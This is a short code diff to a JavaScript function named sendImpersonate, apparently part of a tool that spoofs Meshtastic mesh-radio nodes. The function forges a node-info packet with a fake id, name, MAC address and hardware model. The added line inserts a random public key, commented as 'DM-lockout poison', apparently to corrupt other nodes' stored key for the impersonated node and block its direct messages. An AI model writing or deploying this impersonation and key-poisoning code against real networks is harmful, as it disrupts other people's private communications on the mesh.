@@ -1338,6 +1338,7 @@ async function sendImpersonate() {
         id: "!" + from.toString(16).padStart(8, "0"),
         long_name: "Meshtastic 0000", short_name: "0000",
         macaddr: btoa(String.fromCharCode(...crypto.getRandomValues(new Uint8Array(6)))),
+        public_key: btoa(String.fromCharCode(...crypto.getRandomValues(new Uint8Array(32)))),  // DM-lockout poison
         hw_model: "HELTEC_V3" } })
     : encodeData({ portnum: "TEXT_MESSAGE_APP", payload: imp.text });
   const id = (Math.random() * 0x100000000) >>> 0;
